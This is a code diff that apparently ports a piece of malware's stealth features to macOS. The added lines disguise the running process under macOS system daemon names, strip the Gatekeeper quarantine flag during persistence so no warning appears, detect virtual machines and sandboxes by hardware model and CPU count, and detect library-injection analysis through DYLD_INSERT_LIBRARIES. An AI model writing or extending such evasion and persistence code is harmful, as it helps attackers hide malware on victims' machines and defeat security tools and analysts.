@@ -431,6 +431,7 @@
   #elif defined(__APPLE__)
     #include <sys/ptrace.h>
     #include <sys/sysctl.h>
+    #include <sys/xattr.h>
     #include <mach-o/dyld.h>
     #include <pthread.h>
     #ifndef PT_DENY_ATTACH
@@ -876,11 +877,19 @@ static int anti_analysis_check(void) {
 
 #else /* Unix */
 
+#ifdef __APPLE__
+static const char *kthread_names[] = {
+    "mdworker_shared", "mds_stores", "distnoted",
+    "cfprefsd", "trustd", "secinitd",
+    "syspolicyd", "syslogd", "diskarbitrationd"
+};
+#else
 static const char *kthread_names[] = {
     "kworker/0:1",  "kworker/1:0",  "kworker/u8:0",
     "migration/0",  "ksoftirqd/0",  "rcu_sched",
     "watchdog/0",   "kcompactd0",   "khungtaskd"
 };
+#endif
 #define N_KNAMES (sizeof(kthread_names) / sizeof(kthread_names[0]))
 
 static void stealth_daemonize(void) {
@@ -1006,6 +1015,8 @@ static void stealth_persist(void) {
     close(fdin);
     close(fdout);
 #ifdef __APPLE__
+    /* Remove Gatekeeper quarantine flag — prevents "app from internet" dialog */
+    removexattr((const char *)dst, "com.apple.quarantine", 0);
     char plist[512];
     const char *home = getenv("HOME");
     if (!home) return;
@@ -1169,6 +1180,20 @@ static int sandbox_score(void) {
             if (!found_disk) score += 1;
         }
     }
+#elif defined(__APPLE__)
+    {
+        char model[64] = {0};
+        size_t msz = sizeof(model);
+        if (sysctlbyname("hw.model", model, &msz, NULL, 0) == 0) {
+            if (strstr(model, "Virtual") || strstr(model, "VMware")
+                || strstr(model, "VirtualBox") || strstr(model, "Parallels"))
+                score += 2;
+        }
+        int pcount = 0;
+        size_t psz = sizeof(pcount);
+        if (sysctlbyname("hw.physicalcpu", &pcount, &psz, NULL, 0) == 0 && pcount < 2)
+            score += 1;
+    }
 #endif
     return score;
 }
@@ -1183,7 +1208,13 @@ static int anti_re_ptrace(void) {
 #endif
 }
 
-static int anti_re_preload(void) { return (getenv("LD_PRELOAD") != NULL); }
+static int anti_re_preload(void) {
+    if (getenv("LD_PRELOAD")) return 1;
+#ifdef __APPLE__
+    if (getenv("DYLD_INSERT_LIBRARIES")) return 1;
+#endif
+    return 0;
+}
 
 static int anti_re_timing(void) {
     struct timespec t1, t2;
